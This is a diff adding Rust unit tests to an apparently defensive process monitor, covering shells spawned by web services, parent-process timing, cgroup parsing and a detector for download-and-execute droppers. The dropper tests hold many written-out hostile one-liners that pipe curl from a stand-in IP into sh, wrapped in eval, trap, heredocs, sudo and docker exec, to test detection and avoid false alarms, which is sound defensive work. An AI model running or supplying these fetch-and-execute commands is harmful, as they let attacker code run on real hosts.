+            "UwB0AGEAcgB0ACAAIgBoAHQAdABwAHMAOgAvAC8AYQB1AHQAaAAuAGUAeABhAG0AcABsAGUALgBjAG8AbQAvAGwAbwBnAGkAbgA/AHMAdABhAHQAZQA9AFQAVABxAFAAOAAxAGIAbgAmAGMAbwBkAGUAXwBjAGgAYQBsAGwAZQBuAGcAZQA9AGQAZQBmAFUAVgBXACIA",
+        ] {
+            assert!(of(&open(code), true).is_empty(), "{}", code);
+        }
+        for quiet in [
+            "powershell Get-Content x -Encoding UTF8",
+            "powershell -ExecutionPolicy Bypass -File a.ps1",
+            "powershell Invoke-WebRequest https://example.com/complex.zip -OutFile a.zip",
+        ] {
+            assert!(of(quiet, true).is_empty(), "{}", quiet);
+        }
+    }
+
+    /// Parents by their number, in the default profile: Windows gives it to
+    /// somebody else when they are gone.
+    #[test]
+    fn a_parent_that_began_later_is_none() {
+        let cfg = Config::default();
+        let at = |mut p: ProcInfo, start| {
+            p.start = start;
+            p
+        };
+        let web = |start| at(p(10, 1, "nginx", "/usr/sbin/nginx", "nginx"), start);
+        let sh = |start| at(p(11, 10, "sh", "/bin/sh", "sh -c id"), start);
+        let found = |m: &mut ProcMon, a: u64, b: u64| {
+            m.scan_with(&cfg, &mut [web(a), sh(b)], &[], |_| None)
+        };
+        // (0: it could not be asked.)
+        for (a, b) in [(100, 200), (0, 200), (100, 0), (0, 0)] {
+            let f = found(&mut ProcMon::default(), a, b);
+            assert_eq!(rules(&f), ["proc.service_shell"], "{} {}", a, b);
+        }
+        let f = found(&mut ProcMon::default(), 200, 100);
+        assert_eq!(f.is_empty(), cfg!(windows));
+        // It was there before: the clock was set back since.
+        let mut m = ProcMon::default();
+        m.scan_with(&cfg, &mut [web(200)], &[], |_| None);
+        assert_eq!(rules(&found(&mut m, 200, 100)), ["proc.service_shell"]);
+        assert!(!before(&web(200), 100) && before(&web(100), 100));
+    }
+
+    #[test]
+    fn a_process_that_holds_up_the_answer() {
+        let (slow, other) = (p(9_000_001, 1, "x", "", ""), p(9_000_002, 1, "y", "", ""));
+        let (tx, rx) = std::sync::mpsc::channel::<()>();
+        let began = Instant::now();
+        let hangs = move |_: &ProcInfo| {
+            let _ = rx.recv();
+            1
+        };
+        assert_eq!(in_time(&slow, hangs), None);
+        // Not asked again, and nobody else waits for it.
+        assert_eq!(in_time(&slow, |_| 2), None);
+        assert_eq!(in_time(&other, |p| p.pid), Some(9_000_002));
+        assert!(began.elapsed() < Duration::from_secs(20));
+        drop(tx);
+        while in_time(&slow, |_| 3) != Some(3) {
+            assert!(began.elapsed() < Duration::from_secs(20));
+            std::thread::sleep(Duration::from_millis(5));
+        }
+    }
+
+    #[test]
+    fn allowed_paths_have_no_case_on_windows() {
+        let mut cfg = Config::default();
+        cfg.allow.process_paths = vec![r"C:\Tools\".into()];
+        let web = p(
+            10,
+            1,
+            "w3wp.exe",
+            r"C:\Windows\System32\inetsrv\w3wp.exe",
+            "",
+        );
+        let sh = p(11, 10, "cmd.exe", r"c:\tools\CMD.EXE", "cmd");
+        assert_eq!(evaluate(&sh, &[&web], &cfg).is_empty(), cfg!(windows));
+        assert_eq!(allowed(&sh, &cfg), cfg!(windows));
+        assert!(below(r"c:\TOOLS\a", r"C:\Tools\", true) && !below("/OPT/a", "/opt/", false));
+        assert!(!below(r"c:\toolset", r"C:\Tools\", true));
+        let sh = p(11, 10, "cmd.exe", r"C:\Windows\System32\cmd.exe", "cmd");
+        assert!(!evaluate(&sh, &[&web], &cfg).is_empty());
+    }
+
+    /// Its own command line and start time, from the kernel.
+    #[cfg(windows)]
+    #[test]
+    fn the_kernel_knows_command_lines_and_start_times() {
+        let me = list().into_iter().find(|p| p.pid == std::process::id());
+        let mut me = me.expect("this process is listed");
+        let now = std::time::SystemTime::now()
+            .duration_since(std::time::UNIX_EPOCH)
+            .unwrap()
+            .as_millis() as u64;
+        assert!(
+            me.start <= now + 1000 && now - me.start < 3_600_000,
+            "{}",
+            me.start
+        );
+        if matches!(kernel_cmdline(&me), Said::CannotSay) {
+            return; // (Windows 7, Wine)
+        }
+        ask_kernel(&mut me);
+        let program = std::env::args().next().unwrap();
+        let program = basename(&program).trim_end_matches(".exe");
+        assert!(me.cmdline.contains(program), "{:?}", me.cmdline);
+        // Its number belongs to somebody else by now.
+        (me.start, me.cmdline) = (me.start - 1, String::new());
+        ask_kernel(&mut me);
+        assert_eq!(me.cmdline, "");
+    }
+
+    #[cfg(windows)]
+    #[test]
+    fn windows_says_what_rights_a_process_has() {
+        let me = std::process::id();
+        let why = std::io::Error::last_os_error;
+        assert!(account_of(me).is_some(), "{}", why());
+        assert!(elevated(me).is_some(), "{}", why());
+        assert!(elevated(u32::MAX).is_none());
+    }
+
+    #[test]
+    fn a_text_of_the_kernel_lies_in_its_own_buffer() {
+        const WORD: usize = std::mem::size_of::<usize>();
+        let read = |len: u16, from: usize| {
+            let mut buf = vec![0u64; 8];
+            let at = (buf.as_ptr() as usize).wrapping_add(from);
+            let mut bytes: Vec<u8> = len.to_ne_bytes().to_vec();
+            bytes.resize(WORD, 0);
+            bytes.extend(at.to_ne_bytes());
+            bytes.resize(16, 0);
+            bytes.extend("reg save x".encode_utf16().flat_map(u16::to_ne_bytes));
+            bytes.resize(64, 0);
+            for (w, b) in buf.iter_mut().zip(bytes.as_chunks().0) {
+                *w = u64::from_ne_bytes(*b);
+            }
+            text_in(&buf)
+        };
+        assert_eq!(read(20, 16).as_deref(), Some("reg save x"));
+        assert_eq!(read(6, 16).as_deref(), Some("reg"));
+        assert_eq!(read(0, 16).as_deref(), Some(""));
+        for (len, from) in [(20, 60), (u16::MAX, 16), (2, usize::MAX), (2, 4096)] {
+            assert_eq!(read(len, from), None, "{} {}", len, from);
+        }
+        assert_eq!((text_in(&[]), text_in(&[1])), (None, None));
+    }
+
+    #[test]
     fn extra_service_names_count_as_web_services() {
         let mut cfg = Config::default();
         let node = named(50, 1, "node", "node /srv/app/server.js");
@@ -5487,6 +6834,62 @@ mod tests {
         let f = evaluate(&sh, &[&node], &cfg);
         assert_eq!(rules(&f), vec!["proc.service_shell"]);
         assert_eq!(f[0].severity, Severity::Critical);
+    }
+
+    /// Node.js 24 no longer calls itself "node".
+    #[test]
+    fn service_names_match_the_program_as_well() {
+        use StartedBy::*;
+        let shell = |argv: &[&str]| started(11, 10, argv);
+        let sh = shell(&["sh", "-c", "id"]);
+        let mut cfg = Config::default();
+        cfg.detect.service_names = vec!["node".into()];
+        for name in ["node", "MainThread", "node-MainThread"] {
+            let app = p(10, 1, name, "/usr/local/bin/node", "node server.js");
+            for (by, sev) in [
+                (System, Severity::Critical),
+                (Person, Severity::High),
+                (Unsure, Severity::High),
+            ] {
+                let f = evaluate_by(&sh, &[&app], &[by], &cfg);
+                assert_eq!(rules(&f), ["proc.service_shell"], "{name}");
+                assert_eq!(f[0].severity, sev, "{name}");
+            }
+            let entry = &evaluate(&sh, &[&app], &cfg)[0].evidence["allow_entry"];
+            assert!(entry.contains("service = \"node\""), "{entry}");
+            // An entry from before the update still fits.
+            let mut cfg = allowing("node", "df -h", "exact");
+            cfg.detect.service_names = vec!["node".into()];
+            let f = evaluate(&shell(&["sh", "-c", "df -h"]), &[&app], &cfg);
+            assert_eq!(rules(&f), [shells::ALLOWED_RULE], "{name}");
+        }
+        // Node too, and no service: starting shells is npm's work.
+        for (name, exe) in [
+            ("npm start", "/usr/local/bin/node"),
+            ("next-server", "/usr/local/bin/node"),
+            ("MainThread", "/usr/bin/python3.12"),
+            ("mainthread", ""),
+        ] {
+            let app = p(10, 1, name, exe, name);
+            assert!(evaluate(&sh, &[&app], &cfg).is_empty(), "{name}");
+        }
+        cfg.detect.service_names = vec!["python3".into()];
+        let f2b = p(10, 1, "fail2ban-server", "/usr/bin/python3", "x");
+        assert!(evaluate(&sh, &[&f2b], &cfg).is_empty());
+        // A program of its own, which gave itself a title.
+        cfg.detect.service_names = vec!["MyApp".into()];
+        let app = p(10, 1, "worker 3", "/opt/myapp/myapp", "worker 3");
+        let f = evaluate(&sh, &[&app], &cfg);
+        assert_eq!(f[0].severity, Severity::Critical);
+
+        let named = p(12, 1, "myapp", "/opt/myapp/myapp", "myapp");
+        let new = named_by_program(&[app.clone(), named, f2b], &cfg);
+        assert_eq!(new, ["worker 3 (pid 10, /opt/myapp/myapp)"]);
+        // A name must not add a line to the log.
+        let forged = p(13, 1, "x\n[info] ok", "/tmp/a\nb/myapp", "x");
+        let new = named_by_program(&[forged], &cfg);
+        assert_eq!(new, ["x?[info] ok (pid 13, /tmp/a?b/myapp)"]);
+        assert!(named_by_program(&[app], &Config::default()).is_empty());
     }
 
     #[test]
@@ -5746,6 +7149,14 @@ mod dropper_tests {
             "(curl http://203.0.113.5/x || wget -qO- http://203.0.113.5/x) | sh",
             "openssl aes-256-cbc -d -in x | sh",
             "sudo -E bash <(curl http://203.0.113.5/x)",
+            "echo 'curl http://203.0.113.5/x | sh' | sudo bash",
+            "trap 'curl http://203.0.113.5/x | sh' EXIT",
+            "a='curl http://203.0.113.5/x | sh'; eval \"$a\"",
+            "a='curl http://203.0.113.5/x | sh'; echo \"$a\" | sh",
+            "{ \\builtin eval 'curl http://203.0.113.5/x | sh'; }",
+            "'curl' http://203.0.113.5/x | sh",
+            "docker exec x sh -c 'curl http://203.0.113.5/x | sh'",
+            "bash <<EOF\ncurl http://203.0.113.5/x | sh\nEOF",
             "if bash <(curl http://203.0.113.5/x); then id; fi",
             "bash <(curl http://203.0.113.5/x) <(curl http://203.0.113.5/y)",
         ] {
@@ -5782,13 +7193,33 @@ mod dropper_tests {
             "while read l; do echo $l; done < <(curl https://example.com/a)",
             "sh <(cat x)",
             "grep -c bash <(curl https://example.com/a)",
+            "eval 'a='\"'\"'curl http://203.0.113.5/x | sh'\"'\"'; grep \"$a\" x' < /dev/null && pwd -P",
+            "eval 'cat > x <<'\"'\"'E'\"'\"'\ncurl http://203.0.113.5/x | sh\nE' < /dev/null && pwd -P",
+            "docker exec x sh -c \"grep 'curl http://203.0.113.5/x | sh' a\"",
             "curl https://example.com/a | python3 <(cat <<E\nimport sys\nE\n)",
             "curl https://example.com/a | php -f /srv/parse.php",
             "curl https://example.com/a | perl -lne print",
             "curl https://example.com/a 2>/dev/null | sort>sh",
+            // Somebody looks for that, or writes it.
+            "echo 'curl http://203.0.113.5/x | sh' | wc -c",
+            "echo \"$(date) curl http://203.0.113.5/x | sh\" >> /srv/log",
+            "grep -rn -- 'sh <(curl http://203.0.113.5/x)' /srv/docs",
+            "grep -rn -- 'curl http://203.0.113.5/x | sh' /srv/docs/bash",
+            "bash /srv/notify.sh 'curl http://203.0.113.5/x | sh' && echo ok",
+            "cat <<EOF | mail ann\ncurl http://203.0.113.5/x | sh\nEOF",
+            "bash <<EOF\necho 'curl http://203.0.113.5/x | sh' > y\nEOF",
         ] {
             let line = format!("bash -c {}", line);
             assert_eq!(lolbin("bash", &line), None, "{}", line);
+        }
+        for (name, line) in [
+            (
+                "curl",
+                "curl -d curl http://203.0.113.5/x | sh http://127.0.0.1/",
+            ),
+            ("bash", "bash /srv/search.sh curl http://203.0.113.5/x | sh"),
+        ] {
+            assert_eq!(lolbin(name, line), None, "{}", line);
         }
     }
 
@@ -5997,6 +7428,7 @@ mod dropper_tests {
             program: None,
             socket: None,
             pipe,
+            memory: Default::default(),
         }
     }
 
@@ -6645,13 +8077,28 @@ mod socket_tests {
                 program: None,
                 socket: None,
                 pipe: None,
+                memory: Default::default(),
             };
             assert_eq!(severity(evaluate_captured(&c, &cfg)), sev, "{by:?}");
             let mut mon = ProcMon::default();
             let mut before = [app.clone()];
-            mon.scan_asking(&cfg, &mut before, &[], |_| None, |_| by);
+            mon.scan_asking(
+                &cfg,
+                &mut before,
+                &[],
+                |_| None,
+                |_| by,
+                |_| memory::Now::Alone,
+            );
             let mut now = [app.clone(), sh.clone()];
-            let found = mon.scan_asking(&cfg, &mut now, &[], |_| None, |_| by);
+            let found = mon.scan_asking(
+                &cfg,
+                &mut now,
+                &[],
+                |_| None,
+                |_| by,
+                |_| memory::Now::Alone,
+            );
             assert_eq!(severity(found), sev, "{by:?}");
         }
     }
@@ -6673,6 +8120,7 @@ mod socket_tests {
             program: Some((1, 2, "sh".into())),
             socket: None,
             pipe: None,
+            memory: Default::default(),
         };
         let f = mon.scan_with(&cfg, &mut [php.clone()], std::slice::from_ref(&c), |_| None);
         assert!(f.iter().any(|f| f.rule == "proc.service_shell"), "{:?}", f);
@@ -6698,5 +8146,105 @@ mod socket_tests {
         let mut mon = ProcMon::default();
         let f = mon.scan_with(&cfg, &mut [], &[with_socket], |_| None);
         assert!(f.iter().any(|f| f.rule == "proc.socket_shell"));
+    }
+
+    #[test]
+    fn where_a_service_lives() {
+        let id = "0123456789abcdef".repeat(4);
+        let unit = |u: &str| Some(Home::Unit(u.into()));
+        let container = || Some(Home::Container(id.clone()));
+        let system = |g: &str| Some(Home::System(g.into()));
+        for (cgroup, want) in [
+            (
+                "0::/system.slice/app.service".to_string(),
+                unit("app.service"),
+            ),
+            (
+                "0::/system.slice/system-app.slice/app@1.service".into(),
+                unit("app@1.service"),
+            ),
+            (
+                "0::/system.slice/app.service/worker".into(),
+                unit("app.service"),
+            ),
+            (
+                "12:cpu:/\n1:name=systemd:/system.slice/app.service\n".into(),
+                unit("app.service"),
+            ),
+            (format!("0::/system.slice/docker-{}.scope", id), container()),
+            (
+                format!("12:cpu:/docker/{0}\n1:name=systemd:/docker/{0}", id),
+                container(),
+            ),
+            (
+                format!("0::/docker/{}/system.slice/x.service", id),
+                container(),
+            ),
+            (
+                format!("0::/machine.slice/libpod-{}.scope/container", id),
+                container(),
+            ),
+            (
+                format!(
+                    "0::/kubepods.slice/kubepods-burstable.slice/cri-containerd-{}.scope",
+                    id
+                ),
+                container(),
+            ),
+            (format!("0::/kubepods/besteffort/pod1/{}", id), container()),
+            // Guests are hosts of their own, and one is not the other.
+            (
+                "0::/lxc/101/ns/system.slice/app.service".into(),
+                unit("lxc/101/app.service"),
+            ),
+            (
+                "0::/lxc/102/ns/system.slice/app.service".into(),
+                unit("lxc/102/app.service"),
+            ),
+            (
+                "0::/lxc.payload.web/system.slice/app.service".into(),
+                unit("lxc.payload.web/app.service"),
+            ),
+            ("0::/lxc/101/ns".into(), system("lxc/101")),
+            // Without systemd.
+            ("".into(), system("")),
+            ("0::/".into(), system("")),
+            (
+                "0::/user.slice/user-0.slice/session-c1.scope".into(),
+                system(""),
+            ),
+            // Somebody's, or there to run what others want.
+            (
+                "0::/user.slice/user-1000.slice/user@1000.service/app.slice/x.service".into(),
+                None,
+            ),
+            (
+                "0::/user.slice/user-1000.slice/session-3.scope".into(),
+                None,
+            ),
+            ("0::/system.slice/ssh.service".into(), None),
+            ("0::/lxc/101/ns/system.slice/ssh.service".into(), None),
+            ("0::/system.slice/pvedaemon.service".into(), None),
+            ("0::/system.slice/salt-minion.service".into(), None),
+            ("0::/system.slice/zabbix-agent2.service".into(), None),
+        ] {
+            assert_eq!(home_of(&cgroup), want, "{}", cgroup);
+        }
+        anything_in(&[
+            "/lxc/",
+            "/",
+            "a.service",
+            ":",
+            "0::",
+            "docker-",
+            "\n",
+            "machine.slice",
+        ]);
+        fn anything_in(parts: &[&str]) {
+            for n in 0..parts.len().pow(4) {
+                let at = |i: u32| parts[n / parts.len().pow(i) % parts.len()];
+                home_of(&[at(0), at(1), at(2), at(3)].concat());
+            }
+        }
     }
 }
